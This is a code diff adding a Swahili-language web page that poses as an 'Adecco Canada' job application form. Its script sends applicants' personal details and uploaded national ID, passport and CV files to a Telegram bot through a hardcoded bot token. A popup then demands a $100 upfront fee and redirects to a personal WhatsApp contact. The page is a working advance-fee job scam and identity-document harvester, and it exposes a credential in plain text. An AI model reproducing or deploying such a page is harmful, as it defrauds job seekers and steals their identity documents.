@@ -1,0 +1,722 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>MAOMBI YA KAZI ADECCO CANADA</title>
+
+<style>
+
+*{
+margin:0;
+padding:0;
+box-sizing:border-box;
+font-family:Arial,sans-serif;
+}
+
+body{
+background:#f2f4f8;
+display:flex;
+justify-content:center;
+align-items:center;
+min-height:100vh;
+padding:20px;
+}
+
+.container{
+width:100%;
+max-width:750px;
+background:#fff;
+border-radius:18px;
+overflow:hidden;
+box-shadow:0 8px 25px rgba(0,0,0,0.1);
+}
+
+.header{
+background:green;
+color:white;
+padding:35px 25px;
+text-align:center;
+}
+
+.header h1{
+font-size:32px;
+margin-bottom:10px;
+}
+
+.header p{
+font-size:16px;
+line-height:1.6;
+}
+
+.form-container{
+padding:30px;
+}
+
+.progress-bar{
+width:100%;
+height:10px;
+background:#ddd;
+border-radius:20px;
+overflow:hidden;
+margin-bottom:30px;
+}
+
+.progress{
+height:100%;
+width:0%;
+background:green;
+transition:0.4s;
+}
+
+.question{
+display:none;
+animation:fade 0.4s ease;
+}
+
+.question.active{
+display:block;
+}
+
+@keyframes fade{
+from{
+opacity:0;
+transform:translateY(10px);
+}
+to{
+opacity:1;
+transform:translateY(0);
+}
+}
+
+.question h2{
+font-size:24px;
+margin-bottom:15px;
+color:#222;
+}
+
+input,
+select{
+width:100%;
+padding:14px;
+border:1px solid #ccc;
+border-radius:10px;
+font-size:16px;
+margin-top:10px;
+outline:none;
+}
+
+input:focus,
+select:focus{
+border-color:#c8102e;
+}
+
+.note{
+font-size:14px;
+color:#666;
+margin-top:10px;
+}
+
+.buttons{
+display:flex;
+justify-content:space-between;
+margin-top:25px;
+}
+
+button{
+padding:13px 28px;
+border:none;
+border-radius:10px;
+font-size:16px;
+font-weight:bold;
+cursor:pointer;
+}
+
+.next-btn{
+background:green;
+color:white;
+}
+
+.prev-btn{
+background:#777;
+color:white;
+}
+
+.submit-btn{
+background:green;
+color:white;
+}
+
+.loading{
+display:none;
+text-align:center;
+padding:40px 20px;
+}
+
+.loading h2{
+margin-bottom:15px;
+font-size:28px;
+}
+
+.loading p{
+font-size:18px;
+line-height:1.6;
+}
+
+.loader{
+width:70px;
+height:70px;
+border:8px solid #ddd;
+border-top:8px solid #c8102e;
+border-radius:50%;
+animation:spin 1s linear infinite;
+margin:20px auto;
+}
+
+@keyframes spin{
+100%{
+transform:rotate(360deg);
+}
+}
+
+@keyframes popupFade{
+from{
+opacity:0;
+transform:scale(0.8);
+}
+to{
+opacity:1;
+transform:scale(1);
+}
+}
+
+</style>
+</head>
+<body>
+
+<div class="container">
+
+<div class="header">
+
+<h1>MAOMBI YA KAZI ADECCO CANADA</h1>
+
+<p>
+Omba kazi zinazopatikana nchini Canada.<br>
+KUMBUKA: Hii siyo fomu rasmi ya maombi ya kazi. Nimeunda fomu hii rahisi ili iwe rahisi kwangu kutuma maombi yako kwa niaba yako kwa makampuni mbalimbali nchini Canada yanayotoa nafasi za kazi.
+Taarifa zote zitakazotolewa lazima ziwe za kweli na sahihi.
+</p>
+
+</div>
+
+<div class="form-container">
+
+<div class="progress-bar">
+<div class="progress" id="progress"></div>
+</div>
+
+<form id="jobForm">
+
+<!-- QUESTION 1 -->
+<div class="question active">
+
+<h2>1. Chagua Nafasi ya Kazi</h2>
+
+<select name="job" required>
+
+<option value="">Chagua Nafasi ya Kazi</option>
+
+<optgroup label="Utawala na Ofisi">
+<option>Msimamizi wa Ofisi</option>
+<option>Mpokeaji Wageni</option>
+<option>Mpokeaji Wageni wa Kliniki</option>
+</optgroup>
+
+<optgroup label="Ujenzi na Uhandisi">
+<option>Fundi wa Ujenzi</option>
+<option>Fundi Umeme</option>
+<option>Fundi Mabomba</option>
+<option>Fundi Magari</option>
+<option>Seremala</option>
+</optgroup>
+
+<optgroup label="Hoteli na Mgahawa">
+<option>Mpishi</option>
+<option>Msaidizi wa Jikoni</option>
+<option>Mhudumu wa Chakula</option>
+<option>Mhudumu wa Meza</option>
+<option>Mtengeneza Kahawa</option>
+</optgroup>
+
+<optgroup label="Afya na Ulezi">
+<option>Mlezi</option>
+<option>Mhudumu wa Huduma za Nyumbani</option>
+<option>Msaidizi wa Uuguzi</option>
+</optgroup>
+
+<optgroup label="Usafiri na Uwasilishaji">
+<option>Dereva wa Lori</option>
+<option>Mtoaji wa Mizigo</option>
+<option>Dereva wa Pikipiki</option>
+</optgroup>
+
+<optgroup label="Kiwanda na Ghala">
+<option>Mfanyakazi wa Kiwandani</option>
+<option>Mfanyakazi wa Ghala</option>
+</optgroup>
+
+<optgroup label="Kilimo">
+<option>Mfanyakazi wa Shambani</option>
+<option>Mchumaji wa Matunda</option>
+</optgroup>
+
+<optgroup label="Urembo na Saluni">
+<option>Kinyozi</option>
+<option>Fundi wa Saluni na Urembo</option>
+</optgroup>
+
+<optgroup label="Usalama">
+<option>Askari wa Usalama</option>
+</optgroup>
+
+</select>
+
+<div class="buttons">
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 2 -->
+<div class="question">
+
+<h2>2. Jina Lako Kamili</h2>
+
+<input type="text" name="fullname" required placeholder="Weka jina kamili">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 3 -->
+<div class="question">
+
+<h2>3. Jinsia</h2>
+
+<select name="gender" required>
+<option value="">Chagua Jinsia</option>
+<option>Mwanaume</option>
+<option>Mwanamke</option>
+</select>
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 4 -->
+<div class="question">
+
+<h2>4. Kiwango cha Elimu</h2>
+
+<select name="education" required>
+
+<option value="">Chagua Kiwango cha Elimu</option>
+
+<option>Elimu ya Msingi</option>
+<option>Sekondari / High School</option>
+<option>Cheti</option>
+<option>Diploma</option>
+<option>Shahada ya Kwanza</option>
+<option>Shahada ya Uzamili</option>
+<option>PhD / Udaktari</option>
+<option>Mafunzo ya Ufundi</option>
+<option>Hakuna Elimu Rasmi</option>
+
+</select>
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 5 -->
+<div class="question">
+
+<h2>5. Nchi Yako</h2>
+
+<input type="text" name="country" required placeholder="Weka nchi yako">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 6 -->
+<div class="question">
+
+<h2>6. Namba ya Simu</h2>
+
+<input type="text" name="phone" required placeholder="+257...">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 7 -->
+<div class="question">
+
+<h2>7. Barua Pepe</h2>
+
+<input type="email" name="email" required placeholder="example@gmail.com">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 8 -->
+<div class="question">
+
+<h2>8. Pakia Kitambulisho cha Taifa / Kitambulisho cha Serikali</h2>
+
+<input type="file" name="national_id" accept="image/*,.pdf">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 9 -->
+<div class="question">
+
+<h2>9. Pakia Pasipoti</h2>
+
+<input type="file" name="passport" required accept="image/*,.pdf">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Rudi</button>
+<button type="button" class="next-btn">Ifuatayo</button>
+</div>
+
+</div>
+
+<!-- QUESTION 10 -->
+<div class="question">
+
+<h2>10. Pakia CV / Resume</h2>
+
+<input type="file" name="cv" accept=".pdf,.doc,.docx">
+
+<p class="note">
+(Puuza kama huna).
+</p>
+
+<div class="buttons">
+
+<button type="button" class="prev-btn">
+Rudi
+</button>
+
+<button type="submit" class="submit-btn">
+Tuma Maombi
+</button>
+
+</div>
+
+</div>
+
+</form>
+
+<!-- LOADING -->
+<div class="loading" id="loading">
+
+<div class="loader"></div>
+
+<h2>Inatuma maombi yako...</h2>
+
+<p>
+Tafadhali baki kwenye ukurasa huu wakati tunachakata taarifa zako.
+</p>
+
+</div>
+
+<!-- SUCCESS POPUP -->
+<div id="successPopup" style="
+display:none;
+position:fixed;
+top:0;
+left:0;
+width:100%;
+height:100%;
+background:rgba(0,0,0,0.7);
+justify-content:center;
+align-items:center;
+padding:20px;
+z-index:9999;
+">
+
+<div style="
+background:white;
+max-width:650px;
+width:100%;
+padding:35px;
+border-radius:18px;
+text-align:center;
+animation:popupFade 0.4s ease;
+">
+
+<h2 style="
+color:#c8102e;
+font-size:30px;
+margin-bottom:20px;
+">
+Maombi Yametumwa Kikamilifu!
+</h2>
+
+<p style="
+font-size:17px;
+line-height:1.9;
+color:#333;
+">
+
+Tafadhali kumbuka kuwa mimi binafsi hushughulikia maombi ya wateja wangu na kuwasiliana moja kwa moja na waajiri pamoja na makampuni nchini Canada.
+
+Kwa sasa ninachakata maombi yako kwa nafasi ya kazi uliyochagua na pia nitakupatia barua yako ya maombi.
+
+Ada ya awali ya huduma ya <b>$100</b> inahitajika kabla ya kuanza mchakato wa maombi yako, na kiasi kilichobaki cha <b>$100</b> kitalipwa baada ya kupata visa yako.
+
+Nitafuatilia mchakato wako wa maombi hadi utakapofanikiwa kupata visa ya udhamini kwenda Canada.
+
+</p>
+
+<button id="readyBtn" style="
+margin-top:30px;
+background:green;
+color:white;
+border:none;
+padding:16px 35px;
+font-size:18px;
+font-weight:bold;
+border-radius:12px;
+cursor:pointer;
+">
+NDIYO, NIKO TAYARI
+</button>
+
+</div>
+
+</div>
+
+</div>
+</div>
+
+<script>
+
+const questions = document.querySelectorAll(".question");
+const nextBtns = document.querySelectorAll(".next-btn");
+const prevBtns = document.querySelectorAll(".prev-btn");
+const progress = document.getElementById("progress");
+
+let currentQuestion = 0;
+
+function showQuestion(index){
+
+questions.forEach((question,i)=>{
+
+question.classList.remove("active");
+
+if(i === index){
+question.classList.add("active");
+}
+
+});
+
+progress.style.width =
+((index + 1) / questions.length) * 100 + "%";
+
+}
+
+nextBtns.forEach(button=>{
+
+button.addEventListener("click",()=>{
+
+const inputs =
+questions[currentQuestion]
+.querySelectorAll("input,select");
+
+let valid = true;
+
+inputs.forEach(input=>{
+
+if(input.hasAttribute("required") && !input.value){
+
+input.style.borderColor = "red";
+valid = false;
+
+}else{
+
+input.style.borderColor = "#ccc";
+
+}
+
+});
+
+if(valid){
+
+currentQuestion++;
+showQuestion(currentQuestion);
+
+}
+
+});
+
+});
+
+prevBtns.forEach(button=>{
+
+button.addEventListener("click",()=>{
+
+currentQuestion--;
+showQuestion(currentQuestion);
+
+});
+
+});
+
+
+
+// TELEGRAM SETTINGS
+const BOT_TOKEN = "8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4";
+const CHAT_ID = "6258528476";
+
+
+
+// FORM SUBMISSION
+document.getElementById("jobForm")
+.addEventListener("submit", async function(e){
+
+e.preventDefault();
+
+document.getElementById("jobForm")
+.style.display = "none";
+
+document.getElementById("loading")
+.style.display = "block";
+
+const formData = new FormData(this);
+
+const message = `
+🇨🇦 OMBI JIPYA LA KAZI ADECCO CANADA
+
+👤 Jina Kamili: ${formData.get("fullname")}
+🚻 Jinsia: ${formData.get("gender")}
+🎓 Elimu: ${formData.get("education")}
+🌍 Nchi: ${formData.get("country")}
+📞 Simu: ${formData.get("phone")}
+📧 Barua Pepe: ${formData.get("email")}
+💼 Kazi Iliyoombwa: ${formData.get("job")}
+`;
+
+try{
+
+// SEND MESSAGE
+await fetch(
+`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+{
+method:"POST",
+headers:{
+"Content-Type":"application/json"
+},
+body:JSON.stringify({
+chat_id:CHAT_ID,
+text:message
+})
+}
+);
+
+
+
+// SEND FILES
+const files = [
+formData.get("national_id"),
+formData.get("passport"),
+formData.get("cv")
+];
+
+for(const file of files){
+
+if(file && file.size > 0){
+
+const uploadData = new FormData();
+
+uploadData.append("chat_id", CHAT_ID);
+
+uploadData.append("document", file);
+
+await fetch(
+`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`,
+{
+method:"POST",
+body:uploadData
+}
+);
+
+}
+
+}
+
+}catch(error){
+
+console.log("Telegram Error:", error);
+
+}
+
+
+
+// HIDE LOADING
+document.getElementById("loading")
+.style.display = "none";
+
+
+
+// SHOW SUCCESS POPUP
+document.getElementById("successPopup")
+.style.display = "flex";
+
+});
+
+
+
+// WHATSAPP REDIRECT
+document.getElementById("readyBtn")
+.addEventListener("click",()=>{
+
+window.location.href =
+"https://wa.me/254106769966?text=" +
+encodeURIComponent(
+"Hujambo Steve, nimetuma maombi yangu ya kazi ya ADECCO Canada kikamilifu na niko tayari kuendelea na mchakato."
+);
+
+});
+
+</script>
+
+</body>
+</html>
